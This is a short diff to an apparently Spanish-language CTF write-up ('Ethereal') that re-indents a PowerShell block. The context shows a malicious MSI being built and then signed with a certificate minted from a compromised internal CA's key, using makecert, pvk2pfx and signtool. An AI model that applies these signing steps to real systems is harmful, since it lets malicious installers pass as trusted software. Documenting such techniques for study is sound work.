@@ -53,8 +53,8 @@ light.exe -out C:\tmp\Ethereal\rick.msi C:\tmp\wix.wixobj
 El flujo de trabajo objetivo aceptaba paquetes firmados por una CA interna comprometida. El informe obtuvo un certificado de firma a partir de `MyCA.cer`/`MyCA.pvk`, creó un PFX y firmó el MSI:<sup>[[1]](#references)</sup>
 ```powershell
 makecert.exe -n "CN=Ethereal" -pe -cy end `
--ic C:\tmp\MyCA.cer -iv C:\tmp\MyCA.pvk -sky signature `
--sv C:\tmp\rick.pvk C:\tmp\rick.cer
+  -ic C:\tmp\MyCA.cer -iv C:\tmp\MyCA.pvk -sky signature `
+  -sv C:\tmp\rick.pvk C:\tmp\rick.cer
 pvk2pfx.exe -pvk C:\tmp\rick.pvk -spc C:\tmp\rick.cer -pfx C:\tmp\rick.pfx
 signtool.exe sign /f C:\tmp\rick.pfx C:\tmp\Ethereal\rick.msi
 ```
